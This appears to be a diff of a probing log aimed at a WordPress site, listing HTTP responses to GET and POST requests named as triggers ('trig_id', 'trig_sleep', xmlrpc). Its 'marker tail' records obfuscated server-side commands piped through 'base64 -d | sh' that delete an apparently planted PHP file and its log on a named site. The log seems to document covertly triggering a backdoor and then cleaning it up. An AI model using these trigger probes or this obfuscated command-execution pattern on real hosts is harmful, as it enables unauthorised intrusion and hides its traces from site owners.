@@ -1,24 +1,30 @@
-Sun Dec 13 13:28:09 UTC 2026
+Sun Dec 13 13:29:27 UTC 2026
 egress:
-48.217.156.228
-== GET path checks ==
-HTTP 200 size=12141 t=0.173912 :: g_wplogin_bare
-HTTP 200 size=12141 t=0.128275 :: g_wplogin_emptyq
-HTTP 200 size=1138807 t=0.388085 :: g_static_q
-HTTP 503 size=807 t=0.174826 :: g_index_q
-HTTP 200 size=0 t=0.139887 :: g_options
-== POST to various paths ==
-HTTP 503 size=807 t=0.207256 :: p_root_benign
-HTTP 503 size=807 t=0.229483 :: p_root_trig_id
-HTTP 503 size=807 t=0.177109 :: p_root_trig_sleep
-HTTP 503 size=807 t=0.140317 :: p_index_trig
-HTTP 503 size=807 t=0.123340 :: p_cron_trig
-HTTP 403 size=1242 t=0.121042 :: p_xmlrpc_trig
-HTTP 503 size=807 t=0.126729 :: p_root_multi
-HTTP 503 size=807 t=0.211448 :: p_root_chunked
-HTTP 200 size=1138807 t=0.361874 :: p_static_benign
-== PUT/PATCH ==
-HTTP 503 size=807 t=0.125172 :: put_root
+128.24.162.209
+== 503 body ==
+<!DOCTYPE html>
+<html style="height:100%">
+<head>
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
+<title> 503 Service Unavailable
+</title><style>@media (prefers-color-scheme:dark){body{background-color:#000!important}}</style></head>
+<body style="color: #444; margin:0;font: normal 14px/20px Arial, Helvetica, sans-serif; height:100%; background-color: #fff;">
+<div style="height:auto; min-height:100%; ">     <div style="text-align: center; width:800px; margin-left: -400px; position:absolute; top: 30%; left:50%;">
+        <h1 style="margin:0; font-size:150px; line-height:150px; font-weight:bold;">503</h1>
+<h2 style="margin-top:20px;font-size: 30px;">Service Unavailable
+</h2>
+<p>The server is temporarily busy, try again later!</p>
+</div></div></body></html>
+
+== browser-like GETs ==
+HTTP 503 size=807 t=0.235753 :: q_a1_browser
+HTTP 503 size=807 t=0.126079 :: q_http
+HTTP 503 size=807 t=0.153951 :: wplogin_action_login
+HTTP 503 size=807 t=0.158571 :: wplogin_lostpw
+HTTP 503 size=807 t=0.181865 :: admin_browser_ck
+HTTP 503 size=807 t=0.274160 :: wpjson_browser
+== browser-like POSTs ==
+HTTP 503 size=807 t=0.290373 :: p_root_browser
+HTTP 503 size=807 t=0.153568 :: p_login_form
 == marker tail ==
-vIExPR0VORA== | base64 -d | sh
-marker 2026-12-13T08:44:12+00:00 uid=1147 cmd=echo cm0gLWYgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzbC5waHAgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzLmxvZzsgbHMgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzKiAyPiYxOyBlY2hvIENMRUFORUQ= | base64 -d | sh
+8:44:12+00:00 uid=1147 cmd=echo cm0gLWYgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzbC5waHAgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzLmxvZzsgbHMgL2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL2k2MTIzKiAyPiYxOyBlY2hvIENMRUFORUQ= | base64 -d | sh
